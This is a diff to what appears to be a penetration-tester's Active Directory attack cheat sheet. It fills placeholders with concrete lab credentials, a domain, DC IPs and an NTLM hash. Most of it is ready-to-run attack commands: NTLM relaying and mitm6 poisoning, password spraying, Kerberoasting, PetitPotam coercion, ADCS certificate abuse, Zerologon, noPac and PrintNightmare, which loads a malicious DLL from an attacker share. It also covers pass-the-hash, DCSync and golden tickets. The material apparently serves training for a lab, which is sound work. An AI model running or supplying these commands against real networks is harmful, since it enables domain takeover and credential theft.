@@ -51,10 +51,10 @@ Invoke-BloodHound -CollectionMethod All -OutputDirectory C:\Temp\
 ```
 ```bash
 # BloodHound-Python (Linux - requires creds)
-bloodhound-python -u <user> -p <pass> -d <domain> -ns <DC-IP> -c all --zip
+bloodhound-python -u forend -p Klmcargo2 -d inlanefreight.local -ns 172.16.5.5 -c all --zip
 
 # NetExec BloodHound collection
-netexec ldap <DC-IP> -u <user> -p <pass> --bloodhound -ns <DC-IP> -c all
+netexec ldap 172.16.5.5 -u forend -p Klmcargo2 --bloodhound -ns 172.16.5.5 -c all
 
 # Key BloodHound Queries to Run:
 # "Find Shortest Paths to Domain Admins"
@@ -66,11 +66,11 @@ netexec ldap <DC-IP> -u <user> -p <pass> --bloodhound -ns <DC-IP> -c all
 ### LDAP Enumeration (from Linux)
 ```bash
 # ldapsearch (Hunt for passwords in descriptions!)
-ldapsearch -x -H ldap://<DC-IP> -D "<user>@<domain>" -w "<pass>" -b "DC=<domain>,DC=<tld>" "(objectClass=user)" sAMAccountName description
+ldapsearch -x -H ldap://172.16.5.5 -D "forend@inlanefreight.local" -w "Klmcargo2" -b "DC=inlanefreight.local,DC=<tld>" "(objectClass=user)" sAMAccountName description
 
 # windapsearch (Python wrapper)
-python3 windapsearch.py --dc-ip <DC-IP> -d <domain> -u <user> -p <pass> --users
-python3 windapsearch.py --dc-ip <DC-IP> -d <domain> -u <user> -p <pass> --da
+python3 windapsearch.py --dc-ip 172.16.5.5 -d inlanefreight.local -u forend -p Klmcargo2 --users
+python3 windapsearch.py --dc-ip 172.16.5.5 -d inlanefreight.local -u forend -p Klmcargo2 --da
 ```
 
 ---
@@ -91,25 +91,25 @@ sudo responder -I eth0 -dwFv --disable-ess
 # 3. Relay
 ntlmrelayx.py -tf relay_targets.txt -smb2support -c "whoami"       # RCE
 ntlmrelayx.py -tf relay_targets.txt -smb2support                   # Dump SAM
-ntlmrelayx.py -t ldaps://<DC-IP> --escalate-user <user>            # LDAP Escalation
+ntlmrelayx.py -t ldaps://172.16.5.5 --escalate-user forend            # LDAP Escalation
 
 # mitm6 + ntlmrelayx (IPv6 DNS poisoning → WPAD → relay)
-sudo mitm6 -d <domain>
-ntlmrelayx.py -6 -t ldaps://<DC-IP> -wh attacker-wpad.<domain> --delegate-access
+sudo mitm6 -d inlanefreight.local
+ntlmrelayx.py -6 -t ldaps://172.16.5.5 -wh attacker-wpad.inlanefreight.local --delegate-access
 ```
 
 ### Spraying, AS-REP Roasting & Kerberoasting
 ```bash
 # Password Spraying (Check lockout policy first!)
-netexec smb <DC-IP> -u users.txt -p 'Summer2024!' --continue-on-success
-kerbrute passwordspray --dc <DC-IP> -d <domain> users.txt 'Password123' # Stealthier
+netexec smb 172.16.5.5 -u users.txt -p 'Summer2024!' --continue-on-success
+kerbrute passwordspray --dc 172.16.5.5 -d inlanefreight.local users.txt 'Password123' # Stealthier
 
 # AS-REP Roasting (Users without Kerberos pre-auth)
-GetNPUsers.py <domain>/ -usersfile users.txt -dc-ip <DC-IP> -outputfile asrep_hashes.txt -no-pass
+GetNPUsers.py inlanefreight.local/ -usersfile users.txt -dc-ip 172.16.5.5 -outputfile asrep_hashes.txt -no-pass
 hashcat -m 18200 asrep_hashes.txt /usr/share/wordlists/rockyou.txt --force
 
 # Kerberoasting (Request TGS for accounts with SPNs)
-GetUserSPNs.py <domain>/<user>:<pass> -dc-ip <DC-IP> -outputfile kerberoast_hashes.txt
+GetUserSPNs.py inlanefreight.local/forend:Klmcargo2 -dc-ip 172.16.5.5 -outputfile kerberoast_hashes.txt
 hashcat -m 13100 kerberoast_hashes.txt /usr/share/wordlists/rockyou.txt --force
 ```
 ```powershell
@@ -122,27 +122,27 @@ Invoke-Kerberoast -OutputFormat Hashcat | Select-Object -ExpandProperty hash
 ### Modern AD Exploits & Coercion
 ```bash
 # Coercion Attacks (Force DC to authenticate to attacker)
-python3 PetitPotam.py <ATTACKER-IP> <DC-IP>                    # MS-EFSRPC
-python3 printerbug.py <domain>/<user>:<pass>@<DC-IP> <ATTACKER-IP>
-coercer coerce -u <user> -p <pass> -d <domain> -t <DC-IP> -l <ATTACKER-IP>
+python3 PetitPotam.py 172.16.5.200 172.16.5.5                    # MS-EFSRPC
+python3 printerbug.py inlanefreight.local/forend:Klmcargo2@172.16.5.5 172.16.5.200
+coercer coerce -u forend -p Klmcargo2 -d inlanefreight.local -t 172.16.5.5 -l 172.16.5.200
 
 # ADCS (Active Directory Certificate Services) - ESC1 & ESC8
-certipy find -u <user>@<domain> -p <pass> -dc-ip <DC-IP> -vulnerable
+certipy find -u forend@inlanefreight.local -p Klmcargo2 -dc-ip 172.16.5.5 -vulnerable
 # ESC1: Request cert with arbitrary UPN
-certipy req -u <user>@<domain> -p <pass> -ca <CA-NAME> -template <VULN-TEMPLATE> -upn administrator@<domain>
-certipy auth -pfx administrator.pfx -dc-ip <DC-IP>   # Get NTLM hash
+certipy req -u forend@inlanefreight.local -p Klmcargo2 -ca <CA-NAME> -template <VULN-TEMPLATE> -upn administrator@inlanefreight.local
+certipy auth -pfx administrator.pfx -dc-ip 172.16.5.5   # Get NTLM hash
 # ESC8: Relay to CA Web Enrollment
 ntlmrelayx.py -t http://<CA-SERVER>/certsrv/certfnsh.asp -smb2support --adcs --template DomainController
 
 # Zerologon (CVE-2020-1472) - Unauthenticated DC password reset
-python3 cve-2020-1472-exploit.py <DC-NETBIOS-NAME> <DC-IP>
-secretsdump.py -no-pass -just-dc <domain>/<DC-NETBIOS-NAME>$@<DC-IP>
+python3 cve-2020-1472-exploit.py <DC-NETBIOS-NAME> 172.16.5.5
+secretsdump.py -no-pass -just-dc inlanefreight.local/<DC-NETBIOS-NAME>$@172.16.5.5
 
 # noPac (CVE-2021-42278 + CVE-2021-42287) - User to DA
-python3 noPac.py <domain>/<user>:<pass> -dc-ip <DC-IP> --impersonate administrator -shell
+python3 noPac.py inlanefreight.local/forend:Klmcargo2 -dc-ip 172.16.5.5 --impersonate administrator -shell
 
 # PrintNightmare (CVE-2021-1675)
-python3 CVE-2021-1675.py <domain>/<user>:<pass>@<DC-IP> '\\<ATTACKER-IP>\share\malicious.dll'
+python3 CVE-2021-1675.py inlanefreight.local/forend:Klmcargo2@172.16.5.5 '\\172.16.5.200\share\malicious.dll'
 ```
 
 ---
@@ -152,31 +152,31 @@ python3 CVE-2021-1675.py <domain>/<user>:<pass>@<DC-IP> '\\<ATTACKER-IP>\share\m
 ### Hash & Ticket Passes
 ```bash
 # Pass the Hash (PtH)
-netexec smb <target-IP> -u <user> -H <NTLM-hash>
-impacket-wmiexec <domain>/<user>@<IP> -hashes :<NTLM-hash>
-evil-winrm -i <IP> -u <user> -H <NTLM-hash>
+netexec smb <target-IP> -u forend -H 2b576acbe6bcfda7294d6bd18041b8fe
+impacket-wmiexec inlanefreight.local/forend@172.16.5.25 -hashes :2b576acbe6bcfda7294d6bd18041b8fe
+evil-winrm -i 172.16.5.25 -u forend -H 2b576acbe6bcfda7294d6bd18041b8fe
 
 # Pass the Ticket (PtT)
 # Dump tickets: mimikatz# sekurlsa::tickets /export
 export KRB5CCNAME=/path/to/ticket.ccache
-secretsdump.py -k -no-pass <domain>/<user>@<DC-hostname>
+secretsdump.py -k -no-pass inlanefreight.local/forend@<DC-hostname>
 
 # Overpass the Hash (Convert NTLM to Kerberos TGT)
-# mimikatz# sekurlsa::pth /user:<user> /domain:<domain> /ntlm:<hash> /run:powershell.exe
+# mimikatz# sekurlsa::pth /user:forend /domain:inlanefreight.local /ntlm:2b576acbe6bcfda7294d6bd18041b8fe /run:powershell.exe
 ```
 
 ### Remote Execution Methods
 ```bash
 # Impacket Suite
-impacket-psexec <domain>/<user>:<pass>@<IP>      # Noisy, creates service
-impacket-wmiexec <domain>/<user>:<pass>@<IP>     # Less noisy
-impacket-dcomexec <domain>/<user>:<pass>@<IP>    # Uses DCOM
-impacket-smbexec <domain>/<user>:<pass>@<IP>     # File-less
+impacket-psexec inlanefreight.local/forend:Klmcargo2@172.16.5.25      # Noisy, creates service
+impacket-wmiexec inlanefreight.local/forend:Klmcargo2@172.16.5.25     # Less noisy
+impacket-dcomexec inlanefreight.local/forend:Klmcargo2@172.16.5.25    # Uses DCOM
+impacket-smbexec inlanefreight.local/forend:Klmcargo2@172.16.5.25     # File-less
 
 # NetExec (Swiss Army Knife for Lateral Movement)
-netexec smb 192.168.1.0/24 -u <user> -p <pass> -x "whoami"
-netexec winrm <IP> -u <user> -p <pass> -x "whoami"
-netexec mssql <IP> -u <user> -p <pass> -q "SELECT @@version"
+netexec smb 192.168.1.0/24 -u forend -p Klmcargo2 -x "whoami"
+netexec winrm 172.16.5.25 -u forend -p Klmcargo2 -x "whoami"
+netexec mssql 172.16.5.25 -u forend -p Klmcargo2 -q "SELECT @@version"
 ```
 
 ---
@@ -186,19 +186,19 @@ netexec mssql <IP> -u <user> -p <pass> -q "SELECT @@version"
 ### ACL Abuse & DCSync
 ```powershell
 # ACL / ACE Abuse (GenericAll, GenericWrite, WriteOwner, WriteDACL, ForceChangePassword)
-Find-InterestingDomainAcl -ResolveGUIDs | ?{$_.IdentityReferenceName -match "<your-user>"}
+Find-InterestingDomainAcl -ResolveGUIDs | ?{$_.IdentityReferenceName -match "forend"}
 
 # Abuse GenericAll on user (reset password):
 $pass = ConvertTo-SecureString "NewPass123!" -AsPlainText -Force
 Set-DomainUserPassword -Identity <target-user> -AccountPassword $pass
 
 # Abuse GenericAll on group (add self to group):
-Add-DomainGroupMember -Identity "Domain Admins" -Members <your-user>
+Add-DomainGroupMember -Identity "Domain Admins" -Members forend
 ```
 ```bash
 # DCSync (Requires DS-Replication-Get-Changes + DS-Replication-Get-Changes-All)
-secretsdump.py <domain>/<user>:<pass>@<DC-IP>
-# mimikatz# lsadump::dcsync /domain:<domain> /user:krbtgt
+secretsdump.py inlanefreight.local/forend:Klmcargo2@172.16.5.5
+# mimikatz# lsadump::dcsync /domain:inlanefreight.local /user:krbtgt
 ```
 
 ### Delegation Abuse
@@ -212,19 +212,19 @@ Get-DomainComputer -TrustedToAuth | select name, msds-allowedtodelegateto
 ```
 ```bash
 # Abuse Constrained Delegation (S4U2Self / S4U2Proxy)
-getST.py -spn cifs/<target-host> -impersonate Administrator <domain>/<user>:<pass>
+getST.py -spn cifs/<target-host> -impersonate Administrator inlanefreight.local/forend:Klmcargo2
 export KRB5CCNAME=Administrator.ccache
-psexec.py -k -no-pass <domain>/Administrator@<target-host>
+psexec.py -k -no-pass inlanefreight.local/Administrator@<target-host>
 ```
 
 ### Tickets & Persistence
 ```bash
 # Golden Ticket (Requires krbtgt hash, valid for 10 years)
-ticketer.py -nthash <krbtgt-hash> -domain-sid <SID> -domain <domain> Administrator
+ticketer.py -nthash <krbtgt-hash> -domain-sid S-1-5-21-3842939050-3880317879-2865463114 -domain inlanefreight.local Administrator
 export KRB5CCNAME=Administrator.ccache
 
 # Silver Ticket (Requires service account hash, stealthier)
-ticketer.py -nthash <service-hash> -domain-sid <SID> -domain <domain> -spn <service>/<hostname> Administrator
+ticketer.py -nthash <service-hash> -domain-sid S-1-5-21-3842939050-3880317879-2865463114 -domain inlanefreight.local -spn <service>/<hostname> Administrator
 ```
 ```powershell
 # Skeleton Key (Patches LSASS, master password for all users)
@@ -258,7 +258,7 @@ Get-DomainUser -Domain <trustedforest.com>
 Get-DomainComputer -Domain <trustedforest.com>
 ```
 ```bash
-netexec smb <TRUSTED-DC-IP> -u <user>@<domain> -p <pass>
+netexec smb <TRUSTED-DC-IP> -u forend@inlanefreight.local -p Klmcargo2
 ```
 
 ---
@@ -309,10 +309,10 @@ Active Directory Attack Flow
 ---
 
 ## 🔗 Related Topics
-- [[Initial Enumeration & Scanning]]
-- [[Windows Privilege Escalation]]
-- [[Pass the Hash / Pass the Ticket]]
-- [[Pivoting and Tunneling]]
+- [[🔄 Enum_flow]]
+- [[📜 Windows Privilege Escalation Checklist]]
+- [[🧂 13_Pass_The_Hash]] · [[🎟️ 14_Pass_The_Ticket]]
+- [[🔄 00_PIVOT_WORKFLOW]]
 
 ---
 
